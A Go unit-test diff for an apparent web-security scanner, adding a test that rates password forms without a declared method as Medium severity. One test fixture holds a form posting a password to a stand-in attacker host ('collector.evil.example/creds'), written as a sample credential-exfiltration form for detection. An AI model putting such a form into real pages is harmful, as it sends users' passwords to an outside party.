@@ -70,6 +70,24 @@ func TestPasswordInGETFormIsHigh(t *testing.T) {
 	}
 }
 
+// A form with no method attribute defaults to GET in HTML, but on
+// JS-rendered apps the submit handler usually posts via fetch — markup
+// cannot prove which happens, so the implicit case is MEDIUM, not HIGH.
+func TestPasswordFormWithoutMethodIsMedium(t *testing.T) {
+	body := `<form class="flex flex-col gap-4">
+<input type="password" name="pass">
+</form>`
+
+	got := findingsByType(analyzeFormIntegrity("https://app.example.com/login", body))
+	f, ok := got["form_password_in_get"]
+	if !ok {
+		t.Fatalf("implicit-GET password form must still be reported: %+v", got)
+	}
+	if f.Severity != SevMedium {
+		t.Errorf("severity = %v, want Medium for undeclared method", f.Severity)
+	}
+}
+
 func TestPasswordFormPostingToForeignOrigin(t *testing.T) {
 	body := `<form method="POST" action="https://collector.evil.example/creds">
 <input type="password" name="pass">
